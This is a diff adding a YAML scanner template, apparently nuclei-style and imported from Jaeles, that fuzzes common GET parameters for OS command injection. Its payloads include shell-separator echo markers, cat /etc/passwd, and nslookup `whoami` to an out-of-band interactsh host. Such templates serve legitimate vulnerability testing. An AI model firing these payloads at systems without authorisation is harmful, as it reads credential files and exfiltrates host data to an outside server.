@@ -1,0 +1,56 @@
+id: jaeles-fuzz-os-comman-injection
+name: OS Commaind Injection Fuzz
+severity: high
+tags:
+- common
+- jaeles
+info:
+  imported-from: jaeles
+  limitations: Jaeles also puts the payload in form bodies; Phantom does that for JSON bodies seen in traffic.
+requests:
+- method: GET
+  path:
+  - /?id={{payload}}
+  - /?q={{payload}}
+  - /?url={{payload}}
+  - /?page={{payload}}
+  - /?file={{payload}}
+  - /?path={{payload}}
+  - /?search={{payload}}
+  - /?redirect={{payload}}
+  - /?next={{payload}}
+  - /?lang={{payload}}
+  attack: batteringram
+  payloads:
+    payload:
+    - echo%20AGIYMZ$((282037%2B31337))$(echo%20AGIYMZ)AGIYMZ
+    - '%20echo%20AGIYMZ$((282037%2B31337))$(echo%20AGIYMZ)AGIYMZ'
+    - ;echo%20echo%20AGIYMZ$((282037%2B31337))$(echo%20AGIYMZ)AGIYMZ
+    - '&echo%20AGIYMZ$((282037%2B31337))$(echo%20AGIYMZ)AGIYMZ'
+    - '|echo%20AGIYMZ$((282037%2B31337))$(echo%20AGIYMZ)AGIYMZ'
+    - '||echo%20AGIYMZ$((282037%2B31337))$(echo%20AGIYMZ)AGIYMZ'
+    - '&&echo%20AGIYMZ$((282037%2B31337))$(echo%20AGIYMZ)AGIYMZ'
+    - '%0aecho%20AGIYMZ$((282037%2B31337))$(echo%20AGIYMZ)AGIYMZ'
+    - '%3Becho%20AGIYMZ$((282037%2B31337))$(echo%20AGIYMZ)AGIYMZ'
+    - '%26echo%20AGIYMZ$((282037%2B31337))$(echo%20AGIYMZ)AGIYMZ'
+    - '%26%26echo%20AGIYMZ$((282037%2B31337))$(echo%20AGIYMZ)AGIYMZ'
+    - '%7Cecho%20AGIYMZ$((282037%2B31337))$(echo%20AGIYMZ)AGIYMZ'
+    - '%7C%7Cecho%20AGIYMZ$((282037%2B31337))$(echo%20AGIYMZ)AGIYMZ'
+    - '%26%26cat${IFS}/etc/passwd'
+    - '%26%26cat /etc/passwd'
+    - nslookup `whoami`.{{Hostname}}.rce.{{interactsh-url}}
+    - ' nslookup `whoami`.{{Hostname}}.rce.{{interactsh-url}}'
+    - ;nslookup `whoami`.{{Hostname}}.rce.{{interactsh-url}}
+    - '&nslookup `whoami`.{{Hostname}}.rce.{{interactsh-url}}'
+    - '|nslookup `whoami`.{{Hostname}}.rce.{{interactsh-url}}'
+    - '||nslookup `whoami`.{{Hostname}}.rce.{{interactsh-url}}'
+    - '&&nslookup `whoami`.{{Hostname}}.rce.{{interactsh-url}}'
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - (regex("root:[x*]:0:0:|AGIYMZ313374AGIYMZAGIYMZ", header) || regex("root:[x*]:0:0:|AGIYMZ313374AGIYMZAGIYMZ", body))
+  - type: dsl
+    dsl:
+    - contains(interactsh_protocol, "http")
